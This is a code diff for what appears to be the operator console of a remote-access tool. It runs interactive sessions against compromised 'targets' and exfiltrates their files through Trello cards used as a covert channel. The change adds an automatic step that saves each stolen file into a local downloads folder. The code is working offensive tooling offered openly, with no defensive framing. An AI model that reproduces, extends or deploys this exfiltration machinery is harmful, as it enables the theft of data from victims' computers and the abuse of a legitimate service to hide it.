@@ -15,6 +15,7 @@
 #include <ctime>
 #include <vector>
 #include <limits>
+#include <cstring>
 
 // ------------------------------------------------------------
 // Target model
@@ -309,7 +310,7 @@ void RunInteractiveSession(const std::string& targetKey,
 
     std::cout << "Type commands below. Use 'exit' to quit.\n";
     std::cout << "Use '!download <path>' to fetch a file from the target (max 10 MB).\n";
-    std::cout << "Use 'upload <path>' to exfil a file from the target (chunked, any size).\n";
+    std::cout << "Use 'upload <path>' to exfil a file from the target (chunked; auto-saved under downloads\\).\n";
     while (true) {
         std::cout << targetKey << " > ";
         std::string cmd;
@@ -441,7 +442,24 @@ void RunInteractiveSession(const std::string& targetKey,
                 } else {
                     std::cout << "\n[+] Upload complete.\n";
                     std::cout << "Card ID: " << resultCardId << "\n";
-                    std::cout << "Manifest: " << manifestDesc << "\n\n";
+                    std::cout << "Manifest: " << manifestDesc << "\n";
+
+                    std::string originalName = JsonExtractString(
+                        manifestDesc.substr(std::strlen("TRELLO_FILE_MANIFEST:")),
+                        "originalName");
+                    if (originalName.empty())
+                        originalName = "uploaded_file.bin";
+
+                    CreateDirectoryA("downloads", NULL);
+                    std::string localPath = std::string("downloads\\") + originalName;
+                    std::cout << "[*] Downloading to " << localPath << "...\n";
+
+                    std::string dlError;
+                    if (DownloadCardFile(resultCardId, localPath, dlError)) {
+                        std::cout << "[+] Saved: " << localPath << "\n\n";
+                    } else {
+                        std::cout << "[-] Local download failed: " << dlError << "\n\n";
+                    }
                 }
             }
             continue;
